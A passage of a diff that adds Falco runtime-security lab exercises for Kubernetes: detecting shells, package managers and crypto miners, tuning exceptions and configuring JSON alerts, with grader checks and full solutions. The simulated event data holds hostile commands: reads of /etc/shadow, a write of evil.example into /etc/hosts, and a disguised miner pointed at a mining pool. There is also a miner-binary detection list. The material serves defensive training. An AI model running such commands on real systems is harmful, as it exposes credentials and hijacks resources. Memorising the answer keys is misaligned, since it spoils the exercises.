+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "84e73e5aeb7b",
+          "container.name": "app",
+          "container.image.repository": "redis",
+          "container.image.tag": "7.4-alpine",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "cart",
+          "evt.time": "08:10:44.551203918",
+          "evt.datetime": "2026-01-15T08:10:44.551203918Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "redis-cli",
+          "proc.exepath": "/usr/bin/redis-cli",
+          "proc.cmdline": "redis-cli ping",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "f7e50c0b9d19",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "checkout",
+          "evt.time": "08:41:09.774019231",
+          "evt.datetime": "2026-01-15T08:41:09.774019231Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "f7e50c0b9d19",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "checkout",
+          "evt.time": "08:41:15.004211874",
+          "evt.datetime": "2026-01-15T08:41:15.004211874Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/passwd",
+          "proc.name": "cat",
+          "proc.exepath": "/usr/bin/cat",
+          "proc.cmdline": "cat /etc/passwd",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "84e73e5aeb7b",
+          "container.name": "app",
+          "container.image.repository": "redis",
+          "container.image.tag": "7.4-alpine",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "cart",
+          "evt.time": "09:01:02.330194021",
+          "evt.datetime": "2026-01-15T09:01:02.330194021Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c redis-cli info",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The pod is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/shell.txt",
+            "matches": "^\\s*shop/checkout\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The pod is gone and the others still run",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "checkout",
+            "namespace": "shop",
+            "negate": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "web",
+            "query": "status.phase",
+            "namespace": "shop",
+            "equals": "Running"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "cart",
+            "query": "status.phase",
+            "namespace": "shop",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Falco logs through the journal: `journalctl -u falco`.",
+        "cost": 5
+      },
+      {
+        "text": "The default rule *Terminal shell in container* fires when a shell starts with a TTY attached (`proc.tty != 0`). Its output ends with `k8s_ns=... k8s_pod=...`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "journalctl -u falco --no-pager | grep 'shell was spawned'",
+      "echo shop/checkout > /root/incident/shell.txt",
+      "kubectl delete pod checkout -n shop"
+    ],
+    "explanation": "Falco watches system calls through an eBPF probe and matches them against rules. *Terminal shell in container* is one of its most useful defaults: production containers rarely need an interactive shell, so one usually means a human (or an attacker with stolen credentials) is inside.\n\nNon-interactive commands such as `nginx -s reload` or `redis-cli ping` have no TTY and do not match. When an alert fires, the `k8s_ns` and `k8s_pod` fields lead straight to the workload; `container_id` matches `crictl ps` on the node.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/default-rules/",
+      "https://falco.org/docs/concepts/outputs/"
+    ]
+  },
+  {
+    "id": "lab-172",
+    "number": 172,
+    "title": "Write a Falco Rule for Package Managers",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "immutability",
+      "rules"
+    ],
+    "summary": "Detect anyone installing packages inside a running container with a custom Falco rule.",
+    "scenario": "Containers in this cluster are supposed to be immutable, but engineers keep running `apt-get install` inside pods to debug.\n\nCreate `/etc/falco/rules.d/package-management.yaml` with a rule named `Package management process launched in container`:\n\n- It fires when a process named `apt`, `apt-get`, `apk`, `dnf`, `yum`, `pip` or `pip3` **starts inside a container** (keep the binaries in a list).\n- Priority `ERROR`.\n- The output starts with `Package management process launched in container` and includes `user=%user.name command=%proc.cmdline container_id=%container.id image=%container.image.repository k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`.\n\nMake the running Falco load it. Do not edit `/etc/falco/falco_rules.yaml`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: api\n  namespace: shop\n  labels:\n    app: api\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The rule file is valid and loaded",
+        "checks": [
+          {
+            "type": "fileExists",
+            "path": "/etc/falco/rules.d/package-management.yaml"
+          },
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/package-management.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "systemctl is-active falco",
+            "matches": "^active$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/etc/falco/falco_rules.yaml",
+            "pattern": "Package management",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Package managers in containers raise an ERROR",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- apt-get install -y curl >/dev/null 2>&1; kubectl exec api -n shop -- pip3 install requests >/dev/null 2>&1; kubectl exec web -n shop -- ls / >/dev/null 2>&1; journalctl -u falco --no-pager | grep -E \"Error Package management process launched in container \\\\(user=root command=apt-get install -y curl container_id=[0-9a-z]{12} image=\\\\S*nginx k8s_ns=shop k8s_pod=web\\\\)\"",
+            "contains": "apt-get install -y curl"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- apt-get install -y curl >/dev/null 2>&1; kubectl exec api -n shop -- pip3 install requests >/dev/null 2>&1; kubectl exec web -n shop -- ls / >/dev/null 2>&1; journalctl -u falco --no-pager | grep 'Package management' | grep -c 'command=pip3 install requests'",
+            "matches": "^1$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Other commands do not match",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- apt-get install -y curl >/dev/null 2>&1; kubectl exec api -n shop -- pip3 install requests >/dev/null 2>&1; kubectl exec web -n shop -- ls / >/dev/null 2>&1; journalctl -u falco --no-pager | grep 'Package management' | grep -c 'command=ls'",
+            "matches": "^0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Start from the default *Terminal shell in container* rule: `spawned_process and container` are macros from `falco_rules.yaml` you can reuse.",
+        "cost": 5
+      },
+      {
+        "text": "`- list: package_mgmt_binaries` with `items: [...]`, then `proc.name in (package_mgmt_binaries)` in the condition.",
+        "cost": 10
+      },
+      {
+        "text": "Falco only reads rule files at start: `falco --validate FILE`, then `systemctl restart falco`. Test with `kubectl exec web -n shop -- apt-get install -y curl` and `journalctl -u falco`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/package-management.yaml\n- list: package_mgmt_binaries\n  items: [apt, apt-get, apk, dnf, yum, pip, pip3]\n\n- rule: Package management process launched in container\n  desc: A package manager ran inside a container. Containers should be immutable; packages belong in the image build.\n  condition: spawned_process and container and proc.name in (package_mgmt_binaries)\n  output: >\n    Package management process launched in container (user=%user.name command=%proc.cmdline\n    container_id=%container.id image=%container.image.repository k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: ERROR\n  tags: [container, immutability, mitre_persistence]\nEOF",
+      "falco --validate /etc/falco/rules.d/package-management.yaml",
+      "systemctl restart falco",
+      "kubectl exec web -n shop -- apt-get install -y curl",
+      "journalctl -u falco --no-pager | grep 'Package management'"
+    ],
+    "explanation": "A Falco rule has a `condition` (a filter over syscall fields), an `output` template and a `priority`. Macros and lists keep conditions readable and let later files extend them: another team could `append` `zypper` to `package_mgmt_binaries` without touching the rule.\n\n`spawned_process` matches the return of `execve`, and `container` excludes host processes, so the rule fires once per package manager started in any container. Rules in `/etc/falco/rules.d/` survive package upgrades, which overwrite `falco_rules.yaml`.\n\nDetection complements prevention: a read-only root filesystem and a non-root user make `apt-get install` fail; this rule tells you someone tried.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/basic-elements/",
+      "https://falco.org/docs/concepts/rules/supported-fields/"
+    ]
+  },
+  {
+    "id": "lab-173",
+    "number": 173,
+    "title": "Tune a Noisy Falco Rule with an Exception",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "rules",
+      "tuning"
+    ],
+    "summary": "Silence a known-good workload with a narrow rule exception instead of disabling the rule.",
+    "scenario": "The nightly backup in namespace `ops` archives `/etc/shadow` with `tar`, and *Read sensitive file untrusted* alerts on it every night. The on-call team wants to disable the rule entirely.\n\nInstead, add an **exception** to that rule in `/etc/falco/falco_rules.local.yaml` that only skips `tar` running in namespace `ops`. Append it to the rule's existing exceptions; do not edit `/etc/falco/falco_rules.yaml`.\n\nThe rule must keep alerting for any other process in `ops` and for `tar` in other namespaces. Make the running Falco use the change.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: backup\n  namespace: ops\n  labels:\n    app: backup\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n"
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fabe863cf536",
+          "container.name": "app",
+          "container.image.repository": "busybox",
+          "container.image.tag": "1.36",
+          "k8s.ns.name": "ops",
+          "k8s.pod.name": "backup",
+          "evt.time": "02:00:01.104233871",
+          "evt.datetime": "2026-01-13T02:00:01.104233871Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "tar",
+          "proc.exepath": "/usr/bin/tar",
+          "proc.cmdline": "tar -czf /backup/etc.tgz /etc/shadow /etc/passwd",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fabe863cf536",
+          "container.name": "app",
+          "container.image.repository": "busybox",
+          "container.image.tag": "1.36",
+          "k8s.ns.name": "ops",
+          "k8s.pod.name": "backup",
+          "evt.time": "02:00:01.211903114",
+          "evt.datetime": "2026-01-14T02:00:01.211903114Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "tar",
+          "proc.exepath": "/usr/bin/tar",
+          "proc.cmdline": "tar -czf /backup/etc.tgz /etc/shadow /etc/passwd",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "06:12:44.902114377",
+          "evt.datetime": "2026-01-14T06:12:44.902114377Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "cat",
+          "proc.exepath": "/usr/bin/cat",
+          "proc.cmdline": "cat /etc/shadow",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fabe863cf536",
+          "container.name": "app",
+          "container.image.repository": "busybox",
+          "container.image.tag": "1.36",
+          "k8s.ns.name": "ops",
+          "k8s.pod.name": "backup",
+          "evt.time": "02:00:01.088120943",
+          "evt.datetime": "2026-01-15T02:00:01.088120943Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "tar",
+          "proc.exepath": "/usr/bin/tar",
+          "proc.cmdline": "tar -czf /backup/etc.tgz /etc/shadow /etc/passwd",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The backup no longer alerts",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -cE \"Sensitive file.*process=tar.*k8s_ns=ops\"",
+            "matches": "^0$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/etc/falco/falco_rules.local.yaml",
+            "pattern": "exceptions:\\s*append"
+          },
+          {
+            "type": "fileContains",
+            "path": "/etc/falco/falco_rules.yaml",
+            "pattern": "nightly|backup|exceptions",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Real incidents still alert",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -cE \"Sensitive file.*process=cat.*k8s_pod=web\"",
+            "matches": "^1$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec backup -n ops -- cat /etc/shadow >/dev/null 2>&1; journalctl -u falco --no-pager | grep -cE 'Sensitive file.*process=cat.*k8s_ns=ops'",
+            "matches": "^1$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- tar -cf /tmp/x.tar /etc/shadow >/dev/null 2>&1; journalctl -u falco --no-pager | grep -cE 'Sensitive file.*process=tar.*k8s_ns=shop'",
+            "matches": "^1$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Find the namespace and process in the alert: `journalctl -u falco | grep 'Sensitive file'`.",
+        "cost": 5
+      },
+      {
+        "text": "An exception lists `fields` and tuples of `values`: `fields: [k8s.ns.name, proc.name]` with `values: [[ops, tar]]`.",
+        "cost": 10
+      },
+      {
+        "text": "Redefine the rule in `falco_rules.local.yaml` with only `rule`, `exceptions` and `override: {exceptions: append}`; then `systemctl restart falco`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/falco_rules.local.yaml\n# Your custom rules!\n- rule: Read sensitive file untrusted\n  exceptions:\n  - name: nightly_etc_backup\n    fields: [k8s.ns.name, proc.name]\n    comps: [=, =]\n    values:\n    - [ops, tar]\n  override:\n    exceptions: append\nEOF",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep 'Sensitive file'"
+    ],
+    "explanation": "Alert fatigue is how detection dies: once a rule is noisy, people stop reading it or turn it off. Exceptions let you carve out exactly the known-good behaviour, as a tuple of field values, and keep the rule for everything else.\n\nMake exceptions as narrow as the evidence allows. `[ops, tar]` still alerts if an attacker in `ops` uses `cat`, or if `tar` reads `/etc/shadow` anywhere else. Keeping overrides in `falco_rules.local.yaml` (or `rules.d`) means upgrades of the default rules do not wipe your tuning, and `override: exceptions: append` merges with any exceptions the default rule already has.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/exceptions/",
+      "https://falco.org/docs/concepts/rules/overriding/"
+    ]
+  },
+  {
+    "id": "lab-174",
+    "number": 174,
+    "title": "Ship Falco Alerts as JSON to a File",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "logging",
+      "configuration"
+    ],
+    "summary": "Configure Falco's outputs for a log shipper: JSON lines in a file, warnings and above.",
+    "scenario": "The SIEM agent on this node tails `/var/log/falco/events.log` and expects one **JSON** object per line. It should only receive alerts of priority **Warning or higher**.\n\n1. Configure `/etc/falco/falco.yaml` accordingly (JSON output, file output to that path, minimum priority) and make the running Falco use it.\n2. Using the file, find the pod that wrote a file below `/etc`. Write it as `namespace/pod` to `/root/etc-writer.txt`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: api\n  namespace: shop\n  labels:\n    app: api\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n"
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "07:44:20.410237718",
+          "evt.datetime": "2026-01-15T07:44:20.410237718Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "07:44:31.003911267",
+          "evt.datetime": "2026-01-15T07:44:31.003911267Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "cat",
+          "proc.exepath": "/usr/bin/cat",
+          "proc.cmdline": "cat /etc/shadow",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fb98f3627dfc",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "api",
+          "evt.time": "07:52:02.871120034",
+          "evt.datetime": "2026-01-15T07:52:02.871120034Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": false,
+          "evt.is_open_write": true,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/hosts",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c echo 1.2.3.4 evil.example >> /etc/hosts",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Falco writes JSON warnings and above to the file",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "json_output",
+            "equals": true
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "file_output.enabled",
+            "equals": true
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "file_output.filename",
+            "equals": "/var/log/falco/events.log"
+          },
+          {
+            "type": "commandOutput",
+            "command": "jq -r .priority /var/log/falco/events.log | sort -u | tr '\\n' ' '",
+            "matches": "^Error Warning $"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "New alerts arrive in the file",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec api -n shop -- cat /etc/shadow >/dev/null 2>&1; tail -1 /var/log/falco/events.log | jq -r '.output_fields[\"k8s.pod.name\"] + \" \" + .rule'",
+            "matches": "^api Read sensitive file untrusted$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The writer is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/etc-writer.txt",
+            "matches": "^\\s*shop/api\\s*$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Three settings: `json_output: true`, `file_output.enabled: true` (with `filename`), and `priority: warning`.",
+        "cost": 10
+      },
+      {
+        "text": "Falco reads its configuration at start: `systemctl restart falco`.",
+        "cost": 5
+      },
+      {
+        "text": "`jq -r 'select(.rule == \"Write below etc\") | .output_fields[\"k8s.ns.name\"] + \"/\" + .output_fields[\"k8s.pod.name\"]' /var/log/falco/events.log`",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "sed -i -e 's/^json_output: false/json_output: true/' -e 's/^priority: debug/priority: warning/' /etc/falco/falco.yaml",
+      "sed -i '/^file_output:/,/^$/ s/enabled: false/enabled: true/' /etc/falco/falco.yaml",
+      "grep -A3 -E '^(json_output|priority|file_output)' /etc/falco/falco.yaml",
+      "systemctl restart falco",
+      "jq -r 'select(.rule == \"Write below etc\") | .output_fields[\"k8s.ns.name\"] + \"/\" + .output_fields[\"k8s.pod.name\"]' /var/log/falco/events.log > /root/etc-writer.txt",
+      "cat /root/etc-writer.txt"
+    ],
+    "explanation": "Text alerts are for humans; JSON is for machines. With `json_output: true` every alert carries `rule`, `priority`, `time`, `tags` and `output_fields`, so a SIEM can index `k8s.pod.name` or `fd.name` without regex parsing.\n\n`priority` is a threshold: `warning` drops Notice, Informational and Debug alerts, here the interactive shell. Pick it per output channel in production (for example everything to a file, only Critical to a pager through falcosidekick). Outputs are configured independently, so stdout and syslog keep working.",
+    "references": [
+      "https://falco.org/docs/concepts/outputs/channels/",
+      "https://falco.org/docs/reference/daemon/config-options/"
+    ]
+  },
+  {
+    "id": "lab-175",
+    "number": 175,
+    "title": "Repair a Broken Falco Rule File",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "troubleshooting",
+      "rules"
+    ],
+    "summary": "Get Falco running again after a bad rule file, and act on the alert it was meant to raise.",
+    "scenario": "A colleague dropped a crypto-mining rule into `/etc/falco/rules.d/crypto-mining.yaml` and restarted Falco. Falco has not been running since.\n\n1. Fix the rule file so Falco starts. Keep the rule's name, logic and intent (a **critical** alert); do not delete the file or disable the rule.\n2. Once Falco runs, the rule reports a miner in namespace `batch`. Write the pod as `namespace/pod` to `/root/miner.txt` and delete the pod.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: batch\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: report-gen\n  namespace: batch\n  labels:\n    app: report-gen\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: thumbnailer\n  namespace: batch\n  labels:\n    app: thumbnailer\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n"
+      ],
+      "files": [
+        {
+          "path": "/etc/falco/rules.d/crypto-mining.yaml",
+          "content": "- list: miner_binaries\n  items: [xmrig, minerd, cpuminer, ccminer]\n\n- rule: Detect crypto miners\n  desc: A known cryptocurrency miner started, or a process was pointed at a mining pool.\n  condition: spawned_proc and container and (proc.name in (miner_binaries) or proc.cmdline contains \"stratum+tcp\")\n  output: >\n    Crypto miner launched (command=%proc.cmdline exe=%proc.exepath container_id=%container.id\n    image=%container.image.repository k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: CRITICIAL\n  tags: [container, mitre_impact, T1496]\n"
+        }
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "e6a838a17930",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "batch",
+          "k8s.pod.name": "report-gen",
+          "evt.time": "09:20:03.110294003",
+          "evt.datetime": "2026-01-15T09:20:03.110294003Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "python3",
+          "proc.exepath": "/usr/local/bin/python3",
+          "proc.cmdline": "python3 /app/report.py",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "f17cffcb16cd",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "batch",
+          "k8s.pod.name": "thumbnailer",
+          "evt.time": "09:20:41.003921122",
+          "evt.datetime": "2026-01-15T09:20:41.003921122Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "kworker",
+          "proc.exepath": "/tmp/.cache/kworker",
+          "proc.cmdline": "kworker -o stratum+tcp://203.0.113.77:4444 -u 44AFFq5kSiGBoZ --donate-level 1",
+          "proc.pname": "sh",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Falco runs with the rule loaded",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "systemctl is-active falco",
+            "matches": "^active$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/crypto-mining.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/crypto-mining.yaml",
+            "query": "[1].priority",
+            "equals": "CRITICAL"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/crypto-mining.yaml",
+            "query": "[1].rule",
+            "equals": "Detect crypto miners"
+          },
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -E \"Critical Crypto miner launched \\\\(command=kworker -o stratum\\\\+tcp://203\\\\.0\\\\.113\\\\.77:4444\"",
+            "contains": "k8s_pod=thumbnailer"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The miner is dealt with",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/miner.txt",
+            "matches": "^\\s*batch/thumbnailer\\s*$"
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "thumbnailer",
+            "namespace": "batch",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "report-gen",
+            "namespace": "batch"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`systemctl status falco` and `journalctl -u falco` show why it stopped.",
+        "cost": 5
+      },
+      {
+        "text": "There are two mistakes. After fixing the first, restart (or run `falco --validate`) to see the second.",
+        "cost": 5
+      },
+      {
+        "text": "Valid priorities are EMERGENCY, ALERT, CRITICAL, ERROR, WARNING, NOTICE, INFORMATIONAL and DEBUG. The macro for a new process is `spawned_process`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "systemctl status falco",
+      "falco --validate /etc/falco/rules.d/crypto-mining.yaml",
+      "sed -i -e 's/CRITICIAL/CRITICAL/' -e 's/spawned_proc and/spawned_process and/' /etc/falco/rules.d/crypto-mining.yaml",
+      "falco --validate /etc/falco/rules.d/crypto-mining.yaml",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep 'Crypto miner'",
+      "echo batch/thumbnailer > /root/miner.txt",
+      "kubectl delete pod thumbnailer -n batch"
+    ],
+    "explanation": "Falco refuses to start when any rule file is invalid: a typo in one custom rule silently removes *all* runtime detection from the node. Always validate before restarting (`falco --validate FILE`, or `falco -r FILE --dry-run`) and alert on the service itself being down.\n\nNote what the miner did to hide: the binary is called `kworker`, like a kernel thread, and lives in `/tmp/.cache`. Matching on the pool protocol in the command line (`stratum+tcp`) catches renamed binaries that a name list would miss.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/basic-elements/#priority",
+      "https://falco.org/docs/troubleshooting/"
+    ]
+  },
+  {
+    "id": "lab-176",
+    "number": 176,
+    "title": "Reconstruct an Attack from Falco's Event Log",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "forensics",
+      "incident-response",
+      "jq"
+    ],
